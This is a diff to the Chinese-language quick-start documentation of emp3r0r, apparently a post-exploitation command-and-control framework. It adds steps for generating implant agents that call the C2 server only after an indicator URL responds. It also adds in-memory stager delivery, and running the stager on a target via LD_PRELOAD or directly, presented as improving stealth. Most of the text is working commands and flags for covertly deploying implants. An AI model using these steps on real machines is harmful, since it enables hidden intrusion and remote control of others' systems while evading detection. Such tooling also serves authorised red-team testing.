@@ -19,31 +19,40 @@ emp3r0r client --c2-port 12345 --server-wg-key 'key...' --c2-host your.domain.co
 
 这将启动控制台界面。
 
-## 2. 生成 Agent
+## 2. 生成 Agent（启用条件 C2）
 
-您需要生成一个 agent 二进制文件以在目标机器上运行。
+在控制台生成 agent，并设置指示器 URL + 非零等待窗口，使 agent 仅在指示器在线时呼叫 C2。
 
 ```bash
-# 在 emp3r0r 控制台中
-generate --type linux_executable --arch amd64
+# 在 emp3r0r 控制台
+generate --type linux_executable --arch amd64 \
+    --indicator https://example.com/ok.txt \
+    --indicator-wait-min 60 --indicator-wait-max 180
 ```
 
 常用标志：
 
-- `--type`: Payload 类型 (例如 `linux_executable`, `linux_so`, `windows_executable`, `windows_dll`)。默认值：`linux_executable`。
-- `--arch`: 目标架构 (例如 `amd64`, `386`, `arm64`)。默认值：`amd64`。
-- `--cc`: C2 服务器地址 (从证书自动检测)。
+- `--type`: Payload 类型 (`linux_executable`, `linux_so`, `windows_executable`, `windows_dll`)。
+- `--arch`: 目标架构 (`amd64`, `386`, `arm64` 等)。
+- `--indicator`: agent 连 C2 前轮询的 URL。
+- `--indicator-wait-min/--indicator-wait-max`: 轮询回退区间；**wait-max 必须 > 0** 才会启用条件 C2。
+- 其他：`--cc`、`--proxy`、`--cdn`、`--kcp` 按需组合。
 
-生成的 agent 将保存在 `emp3r0r-data/agent` 目录中。
+生成的 agent 保存在 `~/.emp3r0r` 工作目录。
 
-## 3. (可选) 设置 Stager
+## 3. 设置 Stager（推荐隐蔽投递）
 
-如果您想通过小型 stager payload 投递 agent：
+结合 stager + 条件 C2：stager 只在内存解密 agent，agent 在指示器确认前不连 C2。
 
-1.  **启动监听器**：运行独立监听器工具 `emp3r0r-listener`。
-    - 详见 [监听器](<Listener-(zh‐CN).md>)。
-2.  **配置 Stager**：使用 `stager` 模块生成 stager 二进制文件。
-    - 详见 [Linux Stager](<Linux-Stager-(zh‐CN).md>)。
+1. **启动监听器**：提供加密的 agent payload（可用 `emp3r0r-listener`）。
+2. **配置 Stager**：在控制台 `use stager`，设置 `DOWNLOAD_HOST/PORT/PATH/KEY`、`BUILD_EXE`、`ARCH`，`run` 生成 stager。
+3. **配套生成 agent**：在控制台用上面的 `generate --indicator ... --indicator-wait-max > 0` 示例生成带条件 C2 的 agent。
+4. **部署到目标**：上传 `stager.so`（优先）或可执行版。
+5. **执行**：
+   - `.so`：`LD_PRELOAD=./stager.so <cmd>` 或按需用 GDB/语言运行时加载。
+   - 可执行：直接运行 `./stager`。
+
+stager 会解密并启动 agent，agent 等待指示器 OK 后再呼叫 C2，提高隐蔽性。
 
 ## 4. 部署到目标
 
